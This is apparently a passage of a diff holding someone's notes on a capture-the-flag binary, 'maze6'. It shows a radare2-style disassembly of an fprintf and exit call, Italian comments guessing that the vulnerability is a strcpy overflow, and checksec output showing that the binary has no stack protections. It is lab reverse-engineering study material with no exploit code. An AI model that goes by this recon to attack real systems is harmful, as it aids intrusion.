+0x08049271      lea edx, [buf]
+0x08049277      push edx
+0x08049278      push eax
+0x08049279      push str._s_:__s_n          ; 0x804a027 ; "%s : %s\n" ; const char *format
+0x0804927e      push dword [fp]             ; FILE *stream
+0x08049281      call sym.imp.fprintf        ; int fprintf(FILE *stream, const char *format,   ...)
+0x08049286      add esp, 0x10
+
+;a questo punto va a printare su file argv[1], cosa? buf
+
+;the functions in the printf() family produce output according to a format  as  described  below.   The functions printf() and vprintf() write output to stdout, the standard output stream; fprintf() and  vfprintf() write  output  to  the  given  output  stream;  sprintf(),  snprintf(), vsprintf(), and vsnprintf() write to the character string str.
+
+0x08049289      push 0
+0x0804928b      call sym.imp.exit
+
+;immagino che la vuln di questa CTF sia relativa a strcpy
+
+maze6@maze:/maze$ checksec --file=./maze6
+RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH  Symbols     FORTIFY Fortified   Fortifiable FILE
+No RELRO        No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   44 Symbols    No    0       3./maze6
